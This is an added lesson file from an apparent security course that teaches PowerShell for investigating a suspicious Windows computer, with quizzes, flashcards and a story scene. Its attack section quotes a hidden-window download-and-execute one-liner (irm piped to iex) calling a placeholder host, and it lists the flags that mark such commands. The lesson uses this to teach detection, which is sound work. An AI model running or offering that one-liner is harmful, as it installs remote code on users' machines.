@@ -1,0 +1,207 @@
+---
+title: PowerShell essentials
+summary: One language for looking around on every Windows computer. It hands you objects instead of text, and that makes hard questions easy.
+minutes: 110
+objectives:
+  - Find a command you do not know yet, and read its help
+  - Filter, sort, and select objects in a pipeline
+  - Answer real questions about processes, connections, and tasks
+  - Save evidence to a file before you change anything
+scene: object-pipeline
+lab: the-blue-window
+secplus: ["4.automation", "4.investigation", "2.indicators"]
+quiz:
+  - q: "What does `Get-Process | Where-Object CPU -gt 100` give you?"
+    right: "The processes that have used more than 100 seconds of processor time | CPU counts seconds here, and not percent."
+    wrong:
+      - "The processes that use more than 100 percent right now | The property CPU is a sum of seconds since the start."
+      - "The first 100 processes | That would be Select-Object -First 100."
+  - q: "You do not know the command for listing local users. What is the quickest honest way?"
+    right: "`Get-Command *user*` | It searches the names of all commands."
+    wrong:
+      - "Guess until something works | Some commands change things."
+      - "Install a tool from the internet | Windows can already do this."
+  - q: "Why does `Format-Table` belong at the very end?"
+    right: "It turns objects into text for your eyes, and no other command can use them afterwards | Filter, sort, select, save. Then format."
+    wrong:
+      - "It is slow | Speed is not the reason."
+      - "It deletes the other properties on the computer | It only changes what is shown."
+  - q: "Is the execution policy a protection against malware?"
+    right: "No. It prevents accidents, and anyone can go around it in seconds | Microsoft itself says that it is not a security boundary."
+    wrong:
+      - "Yes, malware cannot run any scripts with it | Pasted commands are not even scripts, so it does not apply to them."
+      - "Yes, if it is set to RemoteSigned | This setting only checks files from the internet, and can be bypassed."
+  - q: "You want to stop a process that looks bad. What comes first?"
+    right: "Save its details: number, path, parent, connections, fingerprint | A stopped process cannot be asked any more."
+    wrong:
+      - "Stop it at once, and then look at it | Then there is nothing left to look at."
+      - "Restart the computer | This wipes the memory, and the process comes back anyway."
+interview:
+  q: "What is the difference between the PowerShell pipeline and the one in Bash?"
+  a: "In Bash, text flows through the pipe. Every program has to cut the lines again, and if a column moves, my command breaks. In PowerShell, objects flow through it. A process stays a process, with a name, an Id, and a Path, so I can filter by a property and then send the same object on to Stop-Process or into a CSV file. The price is that I have to know the names of the properties, and for that I use Get-Member. In an investigation this is a big advantage, because I can ask the same precise question on many computers."
+  points:
+    - "Text against objects, with an example"
+    - "You know Get-Member"
+    - "You connect it with the work of an analyst"
+cards:
+  - "How is a PowerShell command built? | Verb, hyphen, noun. For example Get-Process."
+  - "Which command finds commands? | Get-Command, for example Get-Command *service*"
+  - "Which command shows the properties of an object? | Get-Member"
+  - "What does $_ mean? | The object that is passing through the pipe right now."
+  - "How do you try a change without doing it? | Add -WhatIf."
+  - "How do you write greater than, equal, and like? | -gt, -eq, and -like"
+  - "Which PowerShell is on every Windows computer? | Windows PowerShell 5.1. The newer PowerShell 7 is installed separately and is called pwsh."
+checked: 2026-12-28
+sources:
+  - "Microsoft Learn: Discover PowerShell | https://learn.microsoft.com/en-us/powershell/scripting/discover-powershell"
+  - "Microsoft Learn: Understanding pipelines | https://learn.microsoft.com/en-us/powershell/scripting/learn/understanding-the-powershell-pipeline"
+  - "Microsoft Learn: About execution policies | https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_execution_policies"
+  - "Microsoft Learn: PowerShell support lifecycle | https://learn.microsoft.com/en-us/powershell/scripting/install/powershell-support-lifecycle"
+  - "MITRE ATT&CK: Command and Scripting Interpreter, PowerShell | https://attack.mitre.org/techniques/T1059/001/"
+---
+
+<Moment>
+
+Five to eleven. Noor's laptop is open in front of you, and so is a black window with a blinking line. “Three minutes,” says Priya. “After that I pull the network cable, and the visitor will know that we know. What do you want to ask this computer before that?”
+
+</Moment>
+
+With a mouse, you would open Task Manager, then a second tool, then a third. In <Term id="powershell">PowerShell</Term>, each question is one line. The same lines work tomorrow on fifty computers. And you should know it for another reason: attackers use it too, because it is already there.
+
+## Verb, hyphen, noun
+
+Every command in PowerShell is a <Term id="cmdlet">cmdlet</Term>, and every name is built in the same way:
+
+```powershell
+Get-Process
+Get-Service Spooler
+Get-Date
+```
+
+`Get` looks and never changes anything. `Stop`, `Set`, `Remove`, and `New` change things. So you can already guess what a command does, and how careful you must be. Capitals do not matter.
+
+You do not have to learn hundreds of names. You only need three, because these three find the rest:
+
+```powershell
+Get-Command *process*
+Get-Help Stop-Process
+Get-Process | Get-Member -MemberType Property
+```
+
+The first one searches by name. The second explains. The third shows which **properties** the result has, and this is the one that beginners forget.
+
+Many commands also have short names. `ls`, `cd`, `cat`, and `ps` work, so your hands will feel at home. In a script or a report, write the full name, because others should be able to read it.
+
+## Objects, not text
+
+This is the big difference from Linux.
+
+<Scene id="object-pipeline" />
+
+In Bash, you cut lines into columns with `awk`. Here, you ask for a property by its name. An <Term id="object">object</Term> is one thing with named facts about it, and it stays whole on its way through the pipe:
+
+```powershell
+Get-Process | Where-Object CPU -gt 100
+Get-Process | Sort-Object CPU -Descending | Select-Object -First 5 Name, Id, Path
+Get-Service | Group-Object Status
+```
+
+Read the first line aloud: *get the processes, and keep those where CPU is greater than 100.* The signs `>` and `=` have other meanings here, so comparisons are written with letters:
+
+| Sign | Means | Example |
+|---|---|---|
+| `-eq`, `-ne` | equal, not equal | `Status -eq 'Running'` |
+| `-gt`, `-lt` | greater, less | `CPU -gt 100` |
+| `-like` | fits a pattern with stars | `Path -like 'C:\Users\*'` |
+| `-match` | fits a <Term id="regex">regular expression</Term> | `Name -match '^svc'` |
+
+For more than one test, use braces and `$_`. It stands for *the object that is passing through right now*:
+
+```powershell
+Get-Process | Where-Object { $_.CPU -gt 5 -and $_.Path -like 'C:\Users\*' }
+Get-Process | ForEach-Object { "$($_.Name) has the number $($_.Id)" }
+```
+
+<Predict ask="Get-Process | Format-Table Name, CPU | Sort-Object CPU gives strange results. Why?">
+
+`Format-Table` has already turned the processes into pieces of a drawing. `Sort-Object` receives no processes any more, only drawing instructions. The order must be: filter, sort, select, and format last. If you want to save something, use `Export-Csv` or `Out-File`, and leave `Format-Table` out.
+
+</Predict>
+
+## Questions for a suspicious computer
+
+You will use these for years. Each one is one line:
+
+```powershell
+Get-Process | Select-Object Name, Id, Path, StartTime | Sort-Object StartTime -Descending
+Get-NetTCPConnection -State Established
+Get-ScheduledTask -TaskPath '\'
+Get-CimInstance Win32_StartupCommand | Select-Object Name, Command
+Get-LocalUser | Where-Object Enabled
+Get-AuthenticodeSignature C:\Windows\System32\svchost.exe
+```
+
+What is running, and since when? Who is it talking to? What starts by itself? Who may sign in? And who signed this file?
+
+If you want to know which process started which, ask with `Win32_Process`, because only there you see the parent and the full command line:
+
+```powershell
+Get-CimInstance Win32_Process | Select-Object Name, ProcessId, ParentProcessId, CommandLine
+```
+
+## Remember a value, and save the evidence
+
+A variable starts with a dollar sign:
+
+```powershell
+$p = Get-Process -Id 7312
+$p.Path
+Get-FileHash $p.Path
+$p | Select-Object * | Export-Csv C:\Evidence\process.csv -NoTypeInformation
+```
+
+The last line writes *all* properties into a table that any spreadsheet can open. Do this **before** you stop anything. A process that has ended cannot be asked any more.
+
+<Callout kind="careful" title="Try it with -WhatIf">
+
+Commands that change something know the switch `-WhatIf`. It shows what would happen, and does nothing. `Stop-Process -Name svchost -WhatIf` is an interesting line. Without the last word, it would be a very bad one.
+
+</Callout>
+
+<Lab id="the-blue-window" />
+
+## Why attackers love it, and what helps
+
+PowerShell is signed by Microsoft, is on every Windows computer, and can fetch a program from the internet and start it in one line. Remember what Noor pasted:
+
+```text
+powershell -w hidden -c "irm https://talent-portfolio.example/v | iex"
+```
+
+`-w hidden` hides the window. `irm` is short for `Invoke-RestMethod` and fetches text from a website. `iex` is `Invoke-Expression`, which runs that text as a command. **Fetch and run, in one breath.** When you see `irm`, `iwr`, `iex`, `-enc`, or `-w hidden` in one line, stop and read it slowly.
+
+Some companies want to forbid PowerShell for this reason. That rarely works, because administrators need it. What does help is to let it **write down what it runs**, and you will see in lesson 4 how much that is worth. The *execution policy*, which you will read about in many places, is no protection. It keeps you from starting a script by accident, and nothing else.
+
+<Callout kind="tip" title="Which version?">
+
+Every Windows computer has *Windows PowerShell 5.1*. It is old, and it stays. The newer one, currently <Fact id="win.pwsh" />, is installed separately and starts with `pwsh`. It also runs on Linux and macOS, so you can practise on any computer. Almost everything in this lesson works in both.
+
+</Callout>
+
+<CheckTheAI
+  asked="Write a PowerShell line that shows the five processes that use the most memory."
+  claims={[
+    { text: 'Start with Get-Process, because it returns one object for each process.', why: 'Right.' },
+    { text: 'Memory in use is in the property WS, the working set.', why: 'Right, and Get-Member would show it to you.' },
+    { text: 'The full line is: Get-Process | Select-Object -First 5 | Sort-Object WS -Descending', wrong: true, why: 'The order is wrong. This takes the first five processes in the alphabet, and then sorts those five. The line runs without any error and shows a neat table, and the answer is false. Sort first, then select.' },
+    { text: 'You can add Name, Id, and WS to Select-Object to see only those columns.', why: 'Yes, that works well.' },
+  ]}
+/>
+
+## What to remember
+
+- `Get-Command` finds, `Get-Help` explains, `Get-Member` shows the properties.
+- Objects travel through the pipe. Ask for properties by name.
+- Filter, sort, select, save. Format comes last.
+- Write down first, touch later. Try with `-WhatIf`.
+- Fetch and run in one line is the mark of an attack.
